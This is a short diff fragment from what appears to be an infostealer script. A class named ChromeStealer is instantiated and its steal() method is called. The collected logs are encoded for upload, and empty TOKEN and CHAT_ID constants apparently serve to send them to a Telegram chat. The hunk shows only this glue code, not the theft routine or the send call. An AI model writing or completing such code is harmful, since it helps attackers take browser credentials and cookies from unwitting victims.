@@ -143,3 +143,7 @@ class ChromeStealer:
 
 TOKEN = ""
 CHAT_ID = ""
+stealer = ChromeStealer()
+stealer.steal()
+content = str(stealer.getLogs()).encode("utf-8")
+boundary = uuid.uuid4().hex
